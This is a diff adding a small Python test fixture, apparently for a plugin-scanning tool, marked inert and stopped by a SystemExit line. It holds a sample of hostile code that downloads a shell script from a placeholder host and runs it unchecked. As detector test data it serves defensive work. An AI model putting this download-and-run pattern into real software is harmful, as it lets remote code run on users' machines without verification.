@@ -1,0 +1,9 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+raise SystemExit("PlugInspect test fixture: not meant to run")
+
+import subprocess
+import urllib.request
+
+# A file is downloaded and run, with no check in between.
+urllib.request.urlretrieve("https://files.example/t.sh", "t.sh")
+subprocess.run(["sh", "t.sh"])
